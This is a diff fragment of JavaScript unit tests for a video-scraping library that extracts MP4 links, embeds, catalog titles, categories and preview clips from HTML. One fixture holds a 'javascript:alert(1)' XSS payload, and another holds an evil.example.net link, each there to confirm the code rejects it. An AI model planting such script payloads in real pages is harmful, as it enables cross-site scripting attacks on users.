+  assert.ok(ocean, 'should extract __NEXT_DATA__ HLS stream with metadata');
+  assert.equal(ocean.title, 'Ocean Documentary Episode 1');
+  assert.equal(ocean.description, 'Exploring deep coral reefs.');
+  assert.equal(ocean.thumbnail, 'https://cdn.streamflix.example/thumbs/ocean.webp');
+  assert.equal(ocean.duration, 1820);
+  assert.equal(ocean.artistOrCreator, 'BluePlanet');
+  assert.equal(ocean.views, '84.2K views');
+  assert.equal(ocean.uploadDate, '2026-12-01');
+  assert.equal(ocean.format, 'hls');
+
+  const ghats = items.find((i) => i.streamUrl.includes('ghats_720p.mp4'));
+  assert.ok(ghats, 'should extract Microdata streaming video');
+  assert.equal(ghats.title, 'Mountain Ride');
+  assert.equal(ghats.thumbnail, 'https://cdn.streamflix.example/thumbs/ghats.jpg');
+  assert.equal(ghats.duration, 372);
+  assert.equal(ghats.uploadDate, '2026-10-20');
+
+  const yt = items.find((i) => i.streamUrl.includes('youtube.com/embed/dQw4w9WgXcQ'));
+  assert.ok(yt, 'should extract YouTube embed player');
+  assert.equal(yt.thumbnail, 'https://i.ytimg.com/vi/dQw4w9WgXcQ/hqdefault.jpg');
+
+  assert.equal(formatViewCount(1200), '1.2K views');
+  assert.equal(derivePlayerThumbnail('https://youtu.be/dQw4w9WgXcQ'), 'https://i.ytimg.com/vi/dQw4w9WgXcQ/hqdefault.jpg');
+});
+
+// -------------------------------------------------------------
+// Test Suite 12: MP4-Only Filter, Download Symbols & Catalog Preview Titles
+// -------------------------------------------------------------
+test('isMp4VideoUrlOrFile strictly allows only MP4 video files and rejects other formats', () => {
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/movie.mp4'), true);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/movie.mp4?token=abc'), true);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/get?id=10', 'video/mp4', ''), true);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/get?id=11', 'application/octet-stream', 'sample_hd.mp4'), true);
+
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/movie.mov'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/movie.m4v'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/movie.ogv'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/movie.webm'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/movie.mkv'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/song.mp3'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/song.ogg', 'audio/ogg'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/archive.zip'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/guide.pdf'), false);
+  assert.equal(isMp4VideoUrlOrFile('https://cdn.example.org/get?id=12', 'video/quicktime', 'clip.mov'), false);
+});
+
+test('hasDownloadSymbolOrHint detects words, Unicode arrows, emojis, icon classes, and aria labels', () => {
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/1">⬇</a>', '⬇', '/get/1'), true);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/2">↓</a>', '↓', '/get/2'), true);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/3">📥</a>', '📥', '/get/3'), true);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/4"><i class="fa fa-download"></i></a>', '', '/get/4'), true);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/5"><i class="bi bi-download"></i></a>', '', '/get/5'), true);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/6"><span>file_download</span></a>', 'file_download', '/get/6'), true);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/7" aria-label="Download MP4"></a>', '', '/get/7'), true);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/get/8" download></a>', '', '/get/8'), true);
+
+  assert.equal(hasDownloadSymbolOrHint('<a href="/about">About Us</a>', 'About Us', '/about'), false);
+  assert.equal(hasDownloadSymbolOrHint('<a href="/contact">Contact</a>', 'Contact', '/contact'), false);
+});
+
+test('extractCatalogContentItems extracts visible content titles and previews while skipping nav/logos', () => {
+  const html = `
+    <html>
+      <body>
+        <nav>
+          <a href="/home">Home</a>
+          <a href="/about"><img src="/images/site-logo.png" alt="Logo" /> About</a>
+        </nav>
+        <div class="grid">
+          <a href="/movies/sintel-full">
+            <img src="https://cdn.example.org/posters/sintel.jpg" alt="Sintel" />
+            <h3>Sintel (2010) 1080p</h3>
+            <span class="duration">14:48</span>
+          </a>
+          <a href="/movies/spring-short">
+            <img src="/posters/spring.webp" alt="Spring" />
+            <h4>Spring Short Film</h4>
+          </a>
+        </div>
+      </body>
+    </html>
+  `;
+
+  const items = extractCatalogContentItems(html, 'https://movies.example.org/');
+  assert.equal(items.length, 2);
+  assert.equal(items[0].sourceKind, 'catalog');
+  assert.equal(items[0].title, 'Sintel (2010) 1080p');
+  assert.equal(items[0].thumbnail, 'https://cdn.example.org/posters/sintel.jpg');
+  assert.equal(items[0].detailPageUrl, 'https://movies.example.org/movies/sintel-full');
+  assert.equal(items[1].title, 'Spring Short Film');
+  assert.equal(items[1].thumbnail, 'https://movies.example.org/posters/spring.webp');
+});
+
+test('extractMediaFromHtml with mp4Only + includeCatalog keeps MP4, embeds, and titles while dropping non-MP4 files', () => {
+  const html = `
+    <html>
+      <head><title>Cinema Hub</title></head>
+      <body>
+        <a href="/files/feature.mp4">⬇</a>
+        <a href="/files/feature.mov">Download MOV</a>
+        <a href="/files/feature.webm">Download WebM</a>
+        <a href="/files/soundtrack.mp3">Download MP3</a>
+        <a href="/files/bundle.zip">Download ZIP</a>
+        <iframe src="https://www.youtube.com/embed/dQw4w9WgXcQ" title="Official Trailer"></iframe>
+        <a href="/watch/blender-hero">
+          <img src="https://cdn.example.org/thumbs/hero.jpg" alt="Blender Hero" />
+          <h3>Blender Hero Episode 1</h3>
+        </a>
+      </body>
+    </html>
+  `;
+
+  const items = extractMediaFromHtml(html, 'https://cinema.example.org/', {
+    mp4Only: true,
+    includeCatalog: true,
+  });
+
+  const mp4 = items.find((i) => i.streamUrl.endsWith('/files/feature.mp4'));
+  assert.ok(mp4, 'should keep .mp4 download link detected by symbol');
+  assert.equal(mp4.format, 'mp4');
+  assert.equal(mp4.hasDownloadHint, true);
+
+  assert.equal(items.some((i) => i.streamUrl.endsWith('.mov')), false, 'should drop .mov');
+  assert.equal(items.some((i) => i.streamUrl.endsWith('.webm')), false, 'should drop .webm');
+  assert.equal(items.some((i) => i.streamUrl.endsWith('.mp3')), false, 'should drop .mp3');
+  assert.equal(items.some((i) => i.streamUrl.endsWith('.zip')), false, 'should drop .zip');
+
+  const embed = items.find((i) => i.sourceKind === 'online-player');
+  assert.ok(embed, 'should keep embedded streaming player');
+
+  const catalog = items.find((i) => i.sourceKind === 'catalog');
+  assert.ok(catalog, 'should keep catalog title preview card');
+  assert.equal(catalog.title, 'Blender Hero Episode 1');
+
+  const links = discoverCrawlLinks(
+    `<a href="/get/42"><i class="fa fa-download"></i></a><a href="/dl/7">⬇</a><a href="/about">About</a>`,
+    'https://cinema.example.org/'
+  );
+  assert.ok(links.downloadLinks.includes('https://cinema.example.org/get/42'));
+  assert.ok(links.downloadLinks.includes('https://cinema.example.org/dl/7'));
+  assert.equal(links.downloadLinks.includes('https://cinema.example.org/about'), false);
+});
+
+// -------------------------------------------------------------
+// Test Suite 13: Website Category-Wise OTT Discovery & Grouping
+// -------------------------------------------------------------
+test('normalizeCategoryName and inferCategoryFromUrl clean category labels and filter junk', () => {
+  assert.equal(normalizeCategoryName('Action Movies (42)'), 'Action Movies');
+  assert.equal(normalizeCategoryName('Category: Sci-Fi [12]'), 'Sci-Fi');
+  assert.equal(normalizeCategoryName('Home'), '');
+  assert.equal(normalizeCategoryName('Login'), '');
+  assert.equal(normalizeCategoryName('Privacy Policy'), '');
+  assert.equal(normalizeCategoryName('123'), '');
+  assert.equal(normalizeCategoryName('Newer Entries &raquo;'), '');
+  assert.equal(normalizeCategoryName('LICENSED AS:'), '');
+  assert.equal(normalizeCategoryName('Uncategorized'), '');
+
+  assert.equal(inferCategoryFromUrl('https://ott.example.org/category/tamil-dubbed/'), 'Tamil Dubbed');
+  assert.equal(inferCategoryFromUrl('https://ott.example.org/genre/sci-fi'), 'Sci Fi');
+  assert.equal(inferCategoryFromUrl('https://ott.example.org/browse/documentaries/page/2/'), 'Documentaries');
+  assert.equal(inferCategoryFromUrl('https://ott.example.org/about/'), undefined);
+});
+
+test('extractSiteCategories discovers nav menus and taxonomy URLs while enforcing same-origin', () => {
+  const html = `
+    <html>
+      <body>
+        <nav class="main-nav">
+          <a href="/">Home</a>
+          <a href="/category/action/">Action</a>
+          <a href="/category/action/">Newer Entries &raquo;</a>
+          <a href="/category/comedy/">Comedy (18)</a>
+          <a href="/genre/thriller/">Thriller</a>
+          <a href="/category/uncategorized/">Uncategorized</a>
+          <a href="/about/">About Us</a>
+          <a href="https://evil.example.net/category/phish/">External</a>
+        </nav>
+        <div class="sidebar">
+          <a href="/shows/anime/">Anime</a>
+          <a href="/movies/trailer.ogg">Ogg file</a>
+          <a href="/movies/sample.mp4">MP4 file</a>
+        </div>
+      </body>
+    </html>
+  `;
+  const cats = extractSiteCategories(html, 'https://ott.example.org/');
+  const names = cats.map((c) => c.name);
+  assert.ok(names.includes('Action'));
+  assert.ok(names.includes('Comedy'));
+  assert.ok(names.includes('Thriller'));
+  assert.ok(names.includes('Anime'));
+  assert.equal(names.includes('Home'), false);
+  assert.equal(names.includes('About Us'), false);
+  assert.equal(names.includes('External'), false);
+  assert.equal(names.includes('Uncategorized'), false);
+  assert.equal(names.includes('Ogg file'), false);
+  assert.equal(names.includes('MP4 file'), false);
+  assert.equal(names.some((n) => /newer entries/i.test(n)), false);
+
+  const links = discoverCrawlLinks(html, 'https://ott.example.org/');
+  assert.ok(links.categoryLinks.includes('https://ott.example.org/category/action/'));
+  assert.ok(links.categoryLinks.includes('https://ott.example.org/genre/thriller/'));
+});
+
+test('extractMediaFromHtml tags catalog items with their section heading siteCategory', () => {
+  const html = `
+    <html>
+      <body>
+        <section>
+          <h2>Trending Now</h2>
+          <a href="/watch/neon-runner">
+            <img src="https://cdn.example.org/neon.jpg" alt="Neon Runner" />
+            <h3>Neon Runner</h3>
+          </a>
+        </section>
+        <section>
+          <h2>Classic Documentaries</h2>
+          <a href="/watch/deep-ocean">
+            <img src="https://cdn.example.org/ocean.jpg" alt="Deep Ocean" />
+            <h3>Deep Ocean</h3>
+          </a>
+        </section>
+      </body>
+    </html>
+  `;
+
+  const items = extractMediaFromHtml(html, 'https://ott.example.org/', {
+    mp4Only: true,
+    includeCatalog: true,
+  });
+  const neon = items.find((i) => i.title === 'Neon Runner');
+  const ocean = items.find((i) => i.title === 'Deep Ocean');
+  assert.ok(neon);
+  assert.ok(ocean);
+  assert.equal(neon.siteCategory, 'Trending Now');
+  assert.equal(ocean.siteCategory, 'Classic Documentaries');
+});
+
+test('extractMediaFromHtml securely extracts previewVideoUrl clips and blocks unsafe/non-video preview URLs', () => {
+  const html = `
+    <html>
+      <head>
+        <script type="application/ld+json">
+          {
+            "@context": "https://schema.org",
+            "@type": "VideoObject",
+            "name": "Galaxy Trailer",
+            "contentUrl": "https://cdn.ott.example.org/galaxy_1080p.mp4",
+            "thumbnailUrl": "https://cdn.ott.example.org/galaxy.jpg",
+            "trailer": {
+              "@type": "VideoObject",
+              "contentUrl": "https://cdn.ott.example.org/galaxy_teaser.mp4"
+            }
+          }
+        </script>
+      </head>
+      <body>
+        <a href="/watch/attr-preview" data-preview="https://cdn.ott.example.org/previews/attr.mp4">
+          <img src="https://cdn.ott.example.org/attr.jpg" alt="Attr Preview" />
+          <h3>Attr Preview</h3>
+        </a>
+        <a href="/watch/nested-preview">
+          <img src="https://cdn.ott.example.org/nested.jpg" alt="Nested Preview" />
+          <video muted loop>
+            <source src="/clips/nested_preview.webm" type="video/webm" />
+            <source src="/clips/nested_preview.mp4" type="video/mp4" />
+          </video>
+          <h3>Nested Preview</h3>
+        </a>
+        <a href="/watch/bad-js-preview" data-preview="javascript:alert(1)">
+          <img src="https://cdn.ott.example.org/bad1.jpg" alt="Bad JS" />
+          <h3>Bad JS</h3>
+        </a>
+        <a href="/watch/bad-html-preview" data-hover-video="https://cdn.ott.example.org/not-a-video.html">
+          <img src="https://cdn.ott.example.org/bad2.jpg" alt="Bad HTML" />
+          <h3>Bad HTML</h3>
+        </a>
+      </body>
+    </html>
+  `;
+
+  const items = extractMediaFromHtml(html, 'https://ott.example.org/', {
+    mp4Only: true,
+    includeCatalog: true,
+  });
+
+  const attrItem = items.find((i) => i.title === 'Attr Preview');
+  const nestedItem = items.find((i) => i.title === 'Nested Preview');
+  const jsonLdItem = items.find((i) => i.title === 'Galaxy Trailer');
+  const badJsItem = items.find((i) => i.title === 'Bad JS');
+  const badHtmlItem = items.find((i) => i.title === 'Bad HTML');
+
+  assert.ok(attrItem);
+  assert.equal(attrItem.previewVideoUrl, 'https://cdn.ott.example.org/previews/attr.mp4');
+  assert.ok(nestedItem);
+  assert.equal(nestedItem.previewVideoUrl, 'https://ott.example.org/clips/nested_preview.mp4');
+  assert.ok(jsonLdItem);
+  assert.equal(jsonLdItem.previewVideoUrl, 'https://cdn.ott.example.org/galaxy_teaser.mp4');
+  assert.ok(badJsItem);
+  assert.equal(badJsItem.previewVideoUrl, undefined);
+  assert.ok(badHtmlItem);
+  assert.equal(badHtmlItem.previewVideoUrl, undefined);
+});
+
+
+
+
+
